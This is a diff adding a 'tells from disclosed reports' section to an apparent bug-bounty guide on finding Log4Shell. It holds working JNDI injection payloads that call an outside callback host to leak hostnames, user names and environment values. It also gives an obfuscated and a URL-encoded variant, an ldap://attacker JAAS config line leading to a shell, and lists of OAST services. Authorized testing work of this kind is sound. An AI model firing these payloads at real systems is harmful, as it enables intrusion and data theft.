@@ -84,3 +84,15 @@ single DNS lookup (`nslookup <id>.h`) rather than a shell.
 - Reporting callbacks that came from a security scanner/link-preview bot (check source IP/ASN and timing; repeat once).
 - Mass-spraying every header on every host at high rate.
 - Running JNDIExploit shells on production.
+
+## Tells from disclosed reports
+
+About 12 Log4Shell reports (Dec 2021 to 2022), mostly DoD, Acronis, MTN; only a few paid ($50 to $1,000).
+
+- **A bare DNS hit is not enough on some programs.** Krisp closed #1431624 as invalid: the canary token resolved, but no `${hostName}` came back, so it was only a scanner/resolver touching the string. Always send `${jndi:ldap://${hostName}.<id>.<oast>/a}` and show the evaluated label (`ng01-cloud-elk-ls-vm01` in Acronis #1459714).
+- **Leak a real value, not just a hostname.** `${sys:user.name}` returned `solr` on forum.acronis.com (#1430622); `${env:...}` and `${java:version}` work too. Use them to prove evaluation without touching the box.
+- **The URL path and query are as good as headers.** Hits came from `?x=${jndi:...}` (MTN #1425563, DoD #1624137), a login username field (DoD #1423496), a search parameter with the nested form `${j${main:\k5:-Nd}i${spring:k5:-:}ldap://...}`, and Solr `/solr/admin/collections?action=${jndi:ldap://${hostName}.<oast>/a}` (DoD #1631370). URL-encode `$ { }` when the proxy mangles them (`%24%7bjndi%3aldap...`, DoD #1429014).
+- **Do not forget non-default ports.** The MTN host answered only on 8080 and 8443, not 80/443; sweep all web ports of the host.
+- **Mass-scan then confirm by hand.** `log4j-scan` (about 30 headers plus query) and the nuclei CVE-2021-44228 template found most of these; the reports that held up named the exact header or parameter that fired. Callbacks can be late; the Acronis write-up says so and lists alternatives (dig.pm, dnslog.cn, pingb.in, canarytokens) when Collaborator is blocked.
+- **JNDI outside Log4j: config-level sinks.** Debezium/Kafka Connect accepted `database.history.producer.sasl.jaas.config=com.sun.security.auth.module.JndiLoginModule required user.provider.url="ldap://attacker"...`; the server fetched and deserialized the LDAP reply, and a Scala `System.setProperty` gadget re-enabled CommonsCollections to get a shell (Aiven #1529790, $5,000). Check any API that accepts JAAS strings, JDBC URLs or datasource definitions.
+- **Copy the payload from your request log.** Acronis #1425474 (critical, $1,000) printed `${jdni:...}` in its repro text; a misspelled string will never fire, so paste the exact bytes that triggered the callback.
